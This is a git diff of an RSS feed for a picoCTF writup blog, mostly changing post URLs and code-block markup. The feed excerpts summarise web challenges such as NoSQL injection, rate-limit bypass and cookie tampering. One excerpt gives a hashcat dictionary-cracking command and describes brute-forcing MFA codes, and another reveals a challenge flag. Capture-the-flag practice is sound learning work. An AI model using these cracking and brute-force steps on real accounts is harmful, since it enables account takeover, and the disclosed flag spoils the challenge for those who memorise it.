 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;      } &lt;span style=&#34;color:#66d9ef&#34;&gt;catch&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;err&lt;/span&gt;) {
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;        &lt;span style=&#34;color:#a6e22e&#34;&gt;res&lt;/span&gt;.&lt;span style=&#34;color:#a6e22e&#34;&gt;status&lt;/span&gt;(&lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt;).&lt;span style=&#34;color:#a6e22e&#34;&gt;json&lt;/span&gt;({ &lt;span style=&#34;color:#a6e22e&#34;&gt;success&lt;/span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;:&lt;/span&gt; &lt;span style=&#34;color:#66d9ef&#34;&gt;false&lt;/span&gt;, &lt;span style=&#34;color:#a6e22e&#34;&gt;error&lt;/span&gt;&lt;span style=&#34;color:#f92672&#34;&gt;:&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;err&lt;/span&gt;.&lt;span style=&#34;color:#a6e22e&#34;&gt;message&lt;/span&gt; });
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;      }
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;This is a Mongo db, with nosql, as suggested by the challenge name. What&amp;rsquo;s immediately interesting is that the email and password are parsed as &lt;em&gt;json&lt;/em&gt;. Here is a portswigger &lt;a href=&#34;https://portswigger.net/web-security/nosql-injection&#34;&gt;article&lt;/a&gt; talking about NoSQL injection. I also watched &lt;a href=&#34;https://www.youtube.com/watch?v=zHxgZJCy9fA&#34;&gt;this video&lt;/a&gt;.&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico North-South writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/northsouth-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/northsouth-writeup/</link>
       <pubDate>Mon, 20 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/northsouth-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/northsouth-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;I&amp;rsquo;ve set up geo-based routing - can you outsmart it? You&amp;rsquo;re trying to retrieve the flag, but there&amp;rsquo;s a catch: access to the real service is restricted based on your geographic location. Only requests from a specific region are routed to the server that holds the flag. Everyone else is sent somewhere&amp;hellip; less interesting.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
@@ -186,9 +264,9 @@
     </item>
     <item>
       <title>Pico Secret Box writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/secretbox-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/secretbox-writeup/</link>
       <pubDate>Mon, 20 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/secretbox-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/secretbox-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;I&amp;rsquo;ve set up geo-based routing - can you outsmart it? You&amp;rsquo;re trying to retrieve the flag, but there&amp;rsquo;s a catch: access to the real service is restricted based on your geographic location. Only requests from a specific region are routed to the server that holds the flag. Everyone else is sent somewhere&amp;hellip; less interesting.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
@@ -196,9 +274,9 @@
     </item>
     <item>
       <title>Pico Crack The Gate 2 writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/crackthegate-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/crackthegate-writeup/</link>
       <pubDate>Thu, 16 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/crackthegate-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/crackthegate-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;The login system has been upgraded with a basic rate-limiting mechanism that locks out repeated failed attempts from the same source. We’ve received a tip that the system might still trust user-controlled headers. Your objective is to bypass the rate-limiting restriction and log in using the known email address: &lt;a href=&#34;mailto:ctf-player@picoctf.org&#34;&gt;ctf-player@picoctf.org&lt;/a&gt; and uncover the hidden secret.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
@@ -206,9 +284,9 @@
     </item>
     <item>
       <title>Pico Sql Map 1 writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/sqlmap-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/sqlmap-writeup/</link>
       <pubDate>Thu, 16 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/sqlmap-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/sqlmap-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;You’ve been hired by a shadowy group of pentesters who love a good puzzle. The system looks ordinary, but appearances lie. Somewhere inside, sloppy code and legacy hashing practices left a tiny&amp;hellip;.&lt;/p&gt;
 &lt;hr&gt;
@@ -218,9 +296,9 @@
     </item>
     <item>
       <title>Pico findme writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/findme-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/findme-writeup/</link>
       <pubDate>Wed, 15 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/findme-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/findme-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;Help us test the form by submiting the username as test and password as test!&lt;/p&gt;
 &lt;hr&gt;
@@ -230,9 +308,9 @@
     </item>
     <item>
       <title>Pico Trickster writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/trickster-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/trickster-writeup/</link>
       <pubDate>Wed, 15 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/trickster-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/trickster-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;I found a web app that can help process images: PNG images only!&lt;/p&gt;
 &lt;hr&gt;
@@ -244,9 +322,9 @@
     </item>
     <item>
       <title>Pico JAuth writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/jauth-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/jauth-writeup/</link>
       <pubDate>Tue, 14 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/jauth-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/jauth-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;Most web application developers use third party components without testing their security. Some of the past affected companies are:&lt;/p&gt;
 &lt;ul&gt;
@@ -258,37 +336,37 @@
     </item>
     <item>
       <title>Pico Super Serial writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/superserial-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/superserial-writeup/</link>
       <pubDate>Tue, 14 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/superserial-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/superserial-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;Try to recover the flag stored on this website&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;We have a login page, which upon trying any credentials, we get back the error &lt;code&gt;Fatal error: Uncaught Exception: Unable to open database: unable to open database file in /var/www/html/index.php:5 Stack trace: #0 /var/www/html/index.php(5): SQLite3-&amp;gt;__construct(&#39;../users.db&#39;) #1 {main} thrown in /var/www/html/index.php on line 5&lt;/code&gt;.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;I tried fuzzing, and we got some interesting pages:&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/superserial-writeup/fuzz.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/superserial-writeup/fuzz.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;The authentication.php one would just redirect to index and clear our cookies, the cookie.php one was just empty, and set us a PHP session id, and in robots.txt was &lt;code&gt;Disallow: /admin.phps&lt;/code&gt;, a file which did not exist.&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico No FA writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/nofa-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/nofa-writeup/</link>
       <pubDate>Thu, 09 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/nofa-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/nofa-writeup/</guid>
       <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
 &lt;p&gt;Seems like some data has been leaked! Can you get the flag?&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;We&amp;rsquo;re given a website, its source and a db leak.&lt;/p&gt;
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;The hashes aren&amp;rsquo;t salted at all, and just a sha256, so we can quickly crack the admin&amp;rsquo;s password with hashcat: &lt;code&gt;hashcat -a 0 -m 1400 hashadmin.txt /usr/share/wordlists/rockyou.txt&lt;/code&gt; (&lt;code&gt;-a 0&lt;/code&gt; means dictionary attack, and &lt;code&gt;-m 1400&lt;/code&gt; means sha256).&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/nofa-writeup/hash.png#center&#34;&gt;&lt;/p&gt;
+&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/writeups/nofa-writeup/hash.png#center&#34;&gt;&lt;/p&gt;
 &lt;p&gt;Then, looking at the source, for the admin user there is also a &amp;lsquo;MFA&amp;rsquo; code, which has a 120 second duration, and is a random number from 1000 to 9999. I tried just sending the requests one by one, but it was taking forever, so I tried threads with ThreadPoolExecutor. This was my script:&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico Cookies &amp; More Cookies &amp; Most Cookies writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/picocookies-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/picocookies-writeup/</link>
       <pubDate>Fri, 03 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/picocookies-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/picocookies-writeup/</guid>
       <description>&lt;h2 id=&#34;cookies&#34;&gt;Cookies&lt;/h2&gt;
 &lt;p&gt;I&amp;rsquo;m making a writeup for this because I remember having tried to do this one unsuccessfully a while ago.&lt;/p&gt;
 &lt;p&gt;When first logging in, in the request we can see a &lt;code&gt;Cookie: name=-1&lt;/code&gt; being set. Modifying it to &lt;code&gt;name=1&lt;/code&gt; for example doesn&amp;rsquo;t do much, except getting a &lt;em&gt;That is a cookie! Not very special though&amp;hellip;&lt;/em&gt; response.&lt;/p&gt;
@@ -297,9 +375,9 @@
     </item>
     <item>
       <title>Pico Some Assembly Required 1, 2, 3, 4 Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/someassemblyrequired-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/someassemblyrequired-writeup/</link>
       <pubDate>Thu, 02 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/someassemblyrequired-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/someassemblyrequired-writeup/</guid>
       <description>&lt;h2 id=&#34;some-assembly-required-1&#34;&gt;Some Assembly Required 1&lt;/h2&gt;
 &lt;p&gt;Looking at &lt;code&gt;./G82XCw5CX3.js&lt;/code&gt;, we can see some strange &lt;em&gt;wasm&lt;/em&gt; file getting imported, &lt;code&gt;./JIFxzHyW8W&lt;/code&gt;. I navigated to the directory and it immediately got downloaded.&lt;/p&gt;
 &lt;p&gt;&lt;em&gt;Note - just running strings on the file was fine too, I realised a little later, there wasn&amp;rsquo;t necessarily any need to decompile the wasm.&lt;/em&gt;&lt;/p&gt;
@@ -308,9 +386,9 @@
     </item>
     <item>
       <title>Pico Client-side-again Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/clientsideagain-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/clientsideagain-writeup/</link>
       <pubDate>Wed, 01 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/clientsideagain-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/clientsideagain-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Can you break into this super secure portal?&lt;/p&gt;
 &lt;hr&gt;
@@ -318,7 +396,48 @@
 &lt;h2 id=&#34;identifying-the-vulnerabilities&#34;&gt;Identifying the vulnerabilities&lt;/h2&gt;
 &lt;p&gt;I tried deobfuscating with &lt;a href=&#34;https://deobfuscate.io/&#34;&gt;deobfuscate.io&lt;/a&gt; but that didn&amp;rsquo;t really work.&lt;/p&gt;
 &lt;p&gt;The code looks like so:&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-js&#34; data-lang=&#34;js&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;var&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;_0x5a46&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; [&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;daf93}&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;_again_4&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;this&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Password Verified&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Incorrect password&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;getElementById&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;value&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;substring&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;picoCTF{&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;not_this&amp;#34;&lt;/span&gt;];
+&lt;div class=&#34;highlight&#34;&gt;&lt;div style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;
+&lt;table style=&#34;border-spacing:0;padding:0;margin:0;border:0;&#34;&gt;&lt;tr&gt;&lt;td style=&#34;vertical-align:top;padding:0;margin:0;border:0;&#34;&gt;
+&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 1
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 2
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 3
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 4
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 5
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 6
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 7
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 8
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt; 9
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;10
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;11
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;12
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;13
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;14
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;15
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;16
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;17
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;18
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;19
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;20
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;21
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;22
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;23
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;24
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;25
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;26
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;27
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;28
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;29
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;30
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;31
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;32
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;33
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;34
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;35
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;36
+&lt;/span&gt;&lt;span style=&#34;white-space:pre;-webkit-user-select:none;user-select:none;margin-right:0.4em;padding:0 0.4em 0 0.4em;color:#7f7f7f&#34;&gt;37
+&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;
+&lt;td style=&#34;vertical-align:top;padding:0;margin:0;border:0;;width:100%&#34;&gt;
+&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;&#34;&gt;&lt;code class=&#34;language-js&#34; data-lang=&#34;js&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;&lt;span style=&#34;color:#66d9ef&#34;&gt;var&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;_0x5a46&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; [&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;daf93}&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;_again_4&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;this&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Password Verified&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;Incorrect password&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;getElementById&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;value&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;substring&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;picoCTF{&amp;#34;&lt;/span&gt;, &lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;not_this&amp;#34;&lt;/span&gt;];
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;(&lt;span style=&#34;color:#66d9ef&#34;&gt;function&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;_0x4bd822&lt;/span&gt;, &lt;span style=&#34;color:#a6e22e&#34;&gt;_0x2bd6f7&lt;/span&gt;) {
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  &lt;span style=&#34;color:#66d9ef&#34;&gt;var&lt;/span&gt; &lt;span style=&#34;color:#a6e22e&#34;&gt;_0xb4bdb3&lt;/span&gt; &lt;span style=&#34;color:#f92672&#34;&gt;=&lt;/span&gt; &lt;span style=&#34;color:#66d9ef&#34;&gt;function&lt;/span&gt; (&lt;span style=&#34;color:#a6e22e&#34;&gt;_0x1d68f6&lt;/span&gt;) {
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    &lt;span style=&#34;color:#66d9ef&#34;&gt;while&lt;/span&gt; (&lt;span style=&#34;color:#f92672&#34;&gt;--&lt;/span&gt;&lt;span style=&#34;color:#a6e22e&#34;&gt;_0x1d68f6&lt;/span&gt;) {
@@ -355,40 +474,42 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;    &lt;span style=&#34;color:#a6e22e&#34;&gt;alert&lt;/span&gt;(&lt;span style=&#34;color:#a6e22e&#34;&gt;_0x4b5b&lt;/span&gt;(&lt;span style=&#34;color:#e6db74&#34;&gt;&amp;#34;0x9&amp;#34;&lt;/span&gt;));
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;  }
 &lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;}
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;I gave up and tried reconstructing from the random strings laying around, and tested it, and &lt;code&gt;picoCTF{not_this_again_4daf93}&lt;/code&gt; actually worked.&lt;/p&gt;</description>
+&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/td&gt;&lt;/tr&gt;&lt;/table&gt;
+&lt;/div&gt;
+&lt;/div&gt;&lt;p&gt;I gave up and tried reconstructing from the random strings laying around, and tested it, and &lt;code&gt;picoCTF{not_this_again_4daf93}&lt;/code&gt; actually worked.&lt;/p&gt;</description>
     </item>
     <item>
       <title>Pico Forbidden Paths Writeup</title>
-      <link>https://irinasusca.github.io/writeup-blog/posts/forbiddenpaths-writeup/</link>
+      <link>https://irinasusca.github.io/writeup-blog/writeups/forbiddenpaths-writeup/</link>
       <pubDate>Wed, 01 Apr 2026 00:00:00 +0000</pubDate>
-      <guid>https://irinasusca.github.io/writeup-blog/posts/forbiddenpaths-writeup/</guid>
+      <guid>https://irinasusca.github.io/writeup-blog/writeups/forbiddenpaths-writeup/</guid>
       <description>&lt;h2 id=&#34;challenge-overview&#34;&gt;Challenge overview&lt;/h2&gt;
 &lt;p&gt;Can you get the flag? We know that the website files live in /usr/share/nginx/html/ and the flag is at /flag.txt but the website is filtering absolute file paths. Can you get past the filter to read the flag?&lt;/p&gt;
 &lt;hr&gt;
 &lt;p&gt;The / path indeed doesn&amp;rsquo;t work. This is the solution:&lt;/p&gt;
-&lt;p&gt;&lt;img alt=&#34;challenge-screenshot&#34; loading=&#34;lazy&#34; src=&#34;https://irinasusca.github.io/writeup-blog/posts/forbiddenpaths-writeup/solve.png#center&#34;&gt;&lt;/p&gt;</description>
